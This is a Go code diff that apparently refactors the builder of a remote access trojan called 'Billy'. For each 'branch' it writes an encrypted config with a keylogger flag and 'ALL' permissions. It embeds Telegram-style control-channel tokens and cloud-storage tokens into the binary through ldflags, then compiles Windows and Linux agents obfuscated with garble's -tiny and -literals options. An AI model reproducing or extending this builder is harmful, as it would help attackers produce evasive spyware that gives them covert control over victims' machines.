@@ -3,10 +3,12 @@ package builder
 import (
 	"Billy/internal/branch"
 	"Billy/internal/cli"
-	"Billy/internal/config"
-	"Billy/internal/encryption"
-	"Billy/internal/errs"
-	"Billy/internal/storage"
+	"Billy/pkg/constants"
+	"Billy/pkg/controlChannel"
+	"Billy/pkg/encryption"
+	"Billy/pkg/errs"
+	"Billy/pkg/settings"
+	"Billy/pkg/storage"
 	"crypto/rand"
 	"encoding/json"
 	"fmt"
@@ -33,7 +35,7 @@ func GetBranches(storage storage.CloudStorage, branchManager *branch.Manager) ([
 	return branches, nil
 }
 
-func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName, controlChannelToken, telegramID string) error {
+func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, branchManager *branch.Manager, branchName string, controlChannelInfo controlChannel.ControlChannelInfo, controlChannelToken, telegramID string) error {
 	if err := storage.CheckTokenValid(); err != nil {
 		return err
 	}
@@ -42,7 +44,7 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 		return err
 	}
 
-	randomPath := filepath.Join(config.BranchesDir, generateRandomPath(32))
+	randomPath := filepath.Join(constants.BranchesDir, generateRandomPath(32))
 
 	branch := &branch.Branch{
 		Name:    branchName,
@@ -67,7 +69,7 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 		return err
 	}
 
-	if err := compileRAT(storage, tmpDir, controlChannelToken, branch.Path, *encryptionKeys, storageInfo.Name); err != nil {
+	if err := compileRAT(tmpDir, controlChannelInfo.Name, controlChannelToken, branch.Path, *encryptionKeys, storageInfo.Name, storage.GetToken()); err != nil {
 		return err
 	}
 
@@ -76,41 +78,44 @@ func AddBranch(storageInfo *storage.StorageInfo, storage storage.CloudStorage, b
 
 }
 
-func createLocalBranchStructure(tmpDir string, botToken, telegramID string, encryptionKeys encryption.EncryptionKeys) error {
-	os.MkdirAll(filepath.Join(tmpDir, config.BinDir), 0755)
-	os.MkdirAll(filepath.Join(tmpDir, config.LogsDir), 0755)
+func createLocalBranchStructure(tmpDir string, controlChannelToken, userID string, encryptionKeys encryption.EncryptionKeys) error {
+	os.MkdirAll(filepath.Join(tmpDir, constants.BinDir), 0755)
+	os.MkdirAll(filepath.Join(tmpDir, constants.LogsDir), 0755)
 
-	branchConfig := map[string]interface{}{
-		"General": map[string]interface{}{
-			"Keylogger": 0,
-			"bot_token": botToken,
-		},
-		"Users": map[string]interface{}{
-			telegramID: map[string]interface{}{
-				"language": "eng",
-				"permissions": map[string][]string{
-					"allowed":   {"ALL"},
-					"forbidden": {},
-				},
-			},
-		},
+	permissions := settings.Permissions{
+		Allowed:   []string{"ALL"},
+		Forbidden: []string{},
+	}
+	userSettings := settings.UserSettings{
+		Language:    "eng",
+		Permissions: permissions,
+	}
+	generalSettings := settings.GeneralSettings{
+		Keylogger:  0,
+		MainUserID: userID,
 	}
 
-	encryptedConfig, err := encryptConfig(branchConfig, encryptionKeys.ConfigKey, encryptionKeys.Salt)
+	branchConfig := settings.Settings{
+		General: generalSettings,
+		Users:   make(map[string]settings.UserSettings),
+	}
+	branchConfig.Users[userID] = userSettings
+
+	encryptedConfig, err := encryptConfig(branchConfig, encryptionKeys.SettingsKey, encryptionKeys.Salt)
 	if err != nil {
 		return err
 	}
 
-	if err := os.WriteFile(filepath.Join(tmpDir, config.BranchConfigFile), []byte(encryptedConfig), 0644); err != nil {
+	if err := os.WriteFile(filepath.Join(tmpDir, constants.BranchConfigFile), []byte(encryptedConfig), 0644); err != nil {
 		return err
 	}
 
-	os.WriteFile(filepath.Join(tmpDir, config.LogsDir, config.LogFile), []byte{}, 0644)
+	os.WriteFile(filepath.Join(tmpDir, constants.LogsDir, constants.LogFile), []byte{}, 0644)
 
 	return nil
 }
 
-func encryptConfig(config map[string]interface{}, key string, salt string) (string, error) {
+func encryptConfig(config settings.Settings, key string, salt string) (string, error) {
 	data, err := json.Marshal(config)
 	if err != nil {
 		return "", err
@@ -132,31 +137,32 @@ func generateRandomPath(length int) string {
 	return string(b)
 }
 
-func compileRAT(storage storage.CloudStorage, tmpDir string, controlChannelToken, branchPath string, encryptionKeys encryption.EncryptionKeys, storageName string) error {
-	pkgPath := config.AgentInjectedPath
-	outputPathLinux := filepath.Join(tmpDir, config.BinDir, config.AgentFileNameLinux)
-	outputPathWindows := filepath.Join(tmpDir, config.BinDir, config.AgentFileNameWindows)
+func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPath string, encryptionKeys encryption.EncryptionKeys, cloudStorageName string, cloudStorageToken string) error {
+	pkgPath := constants.AgentInjectedPath
+	outputPathLinux := filepath.Join(tmpDir, constants.BinDir, constants.AgentFileNameLinux)
+	outputPathWindows := filepath.Join(tmpDir, constants.BinDir, constants.AgentFileNameWindows)
 
 	encryptionKeysJson, err := encryptionKeys.GetWithJson()
 	if err != nil {
 		return err
 	}
 
-	ldflags := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelToken=%[2]s' "+
-		"-X '%[1]s.RawBranchPath=%[3]s' "+
-		"-X '%[1]s.RawEncryptionKeys=%[4]s' "+
-		"-X '%[1]s.RawCloudStorageName=%[5]s'"+
-		"-X '%[1]s.RawCloudStorageToken=%[6]s' ",
-		pkgPath, controlChannelToken, branchPath, string(encryptionKeysJson), storageName, storage.GetToken())
+	ldflags := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelName=%[2]s' "+
+		"-X '%[1]s.RawControlChannelToken=%[3]s' "+
+		"-X '%[1]s.RawBranchPath=%[4]s' "+
+		"-X '%[1]s.RawEncryptionKeys=%[5]s' "+
+		"-X '%[1]s.RawCloudStorageName=%[6]s'"+
+		"-X '%[1]s.RawCloudStorageToken=%[7]s' ",
+		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
 
 	cmdWindows := exec.Command("garble", "-tiny", "-literals", "build",
 		"-ldflags", ldflags,
 		"-o", outputPathWindows,
-		config.AgentMainFile)
+		constants.AgentMainFile)
 	cmdLinux := exec.Command("garble", "-tiny", "-literals", "build",
 		"-ldflags", ldflags,
 		"-o", outputPathLinux,
-		config.AgentMainFile)
+		constants.AgentMainFile)
 
 	cmdWindows.Env = append(os.Environ(),
 		"GOOS=windows",
